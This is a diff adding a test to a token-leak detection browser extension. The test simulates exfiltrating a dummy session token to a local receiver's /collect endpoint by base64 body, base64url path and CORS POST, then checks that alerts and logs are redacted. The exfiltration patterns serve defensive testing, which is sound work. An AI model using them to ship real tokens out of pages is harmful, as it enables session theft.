@@ -703,3 +703,59 @@ test("Phase 5 Test O: consecutive negative-control suite produces zero findings 
   assert.equal(h.dom.byId.get("alertCount").textContent, "0");
 });
 
+test("Phase 5 Revised Track A: Base64, URL path, and preflighted CORS scenarios detect canary without leaking into logs", async () => {
+  const logs = [];
+  const demo = createDemoServers({ victimPort: 0, receiverPort: 0, log: msg => logs.push(msg) });
+  const { victimOrigin, receiverOrigin } = await demo.start();
+  try {
+    const html = await (await fetch(victimOrigin)).text();
+    for (const id of ["leakBase64", "leakPath", "leakCors", "runTrackAReplay", "labSessionId"]) {
+      assert.ok(html.includes(id), `Missing Track A demo element ${id}`);
+    }
+
+    // Verify OPTIONS preflight succeeds with exact victimOrigin and zero token logs
+    const preflight = await fetch(`${receiverOrigin}/collect`, {
+      method: "OPTIONS",
+      headers: { Origin: victimOrigin, "Access-Control-Request-Method": "POST", "Access-Control-Request-Headers": "Content-Type, X-TokenTrace-Replay" }
+    });
+    assert.equal(preflight.status, 204);
+    assert.equal(preflight.headers.get("access-control-allow-origin"), victimOrigin);
+
+    const b64 = Buffer.from(DEMO_DUMMY_TOKEN, "utf8").toString("base64");
+    const b64Url = b64.replace(/\+/g, "-").replace(/\//g, "_").replace(/=+$/g, "");
+    await fetch(`${receiverOrigin}/collect/${b64Url}`, { method: "GET", headers: { Origin: victimOrigin } });
+    await fetch(`${receiverOrigin}/collect`, { method: "POST", headers: { Origin: victimOrigin, "Content-Type": "application/json", "X-TokenTrace-Replay": "track-a" }, body: JSON.stringify({ event: "demo-cors", session: DEMO_DUMMY_TOKEN }) });
+
+    const joinedLogs = logs.join("\n");
+    assert.equal(joinedLogs.includes(DEMO_DUMMY_TOKEN), false);
+    assert.equal(joinedLogs.includes(b64Url), false);
+    assert.match(joinedLogs, /\/collect\/\[redacted-segment\]/);
+
+    // Extension detection pipeline distinguishes CORS preflight (no alert) vs Base64/Path/CORS POST (3 sanitized alerts)
+    const h = await createPipelineHarness();
+    await h.dom.byId.get("enableBtn").click();
+    await new Promise(r => setTimeout(r, 35));
+
+    // Preflight OPTIONS produces zero alerts
+    await h.sendRequest({ tabId: 1, frameId: 0, initiator: "http://127.0.0.1:4173", method: "OPTIONS", requestId: "t5-opt", url: "http://127.0.0.1:4174/collect" });
+    assert.equal((h.localMap.get("tt_alerts") || []).length, 0);
+
+    // Base64 POST produces sanitized alert
+    await h.sendRequest({ tabId: 1, frameId: 0, initiator: "http://127.0.0.1:4173", method: "POST", requestId: "t5-b64", url: "http://127.0.0.1:4174/collect", requestBody: { raw: [{ bytes: new TextEncoder().encode(JSON.stringify({ event: "demo-base64", encoded: b64 })).buffer }] } });
+    // URL Path GET produces sanitized alert
+    await h.sendRequest({ tabId: 1, frameId: 0, initiator: "http://127.0.0.1:4173", method: "GET", requestId: "t5-path", url: `http://127.0.0.1:4174/collect/${b64Url}` });
+    // Actual CORS POST produces sanitized alert
+    await h.sendRequest({ tabId: 1, frameId: 0, initiator: "http://127.0.0.1:4173", method: "POST", requestId: "t5-cors", url: "http://127.0.0.1:4174/collect", requestBody: { raw: [{ bytes: new TextEncoder().encode(JSON.stringify({ event: "demo-cors", session: DEMO_DUMMY_TOKEN })).buffer }] } });
+
+    const alerts = h.localMap.get("tt_alerts") || [];
+    assert.equal(alerts.length, 3);
+    const alertBlob = JSON.stringify(alerts);
+    assert.equal(alertBlob.includes(DEMO_DUMMY_TOKEN), false);
+    assert.equal(alertBlob.includes(b64), false);
+    assert.equal(alertBlob.includes(b64Url), false);
+    assert.doesNotMatch(alertBlob, /[a-f0-9]{64}/i);
+  } finally {
+    await demo.close();
+  }
+});
+
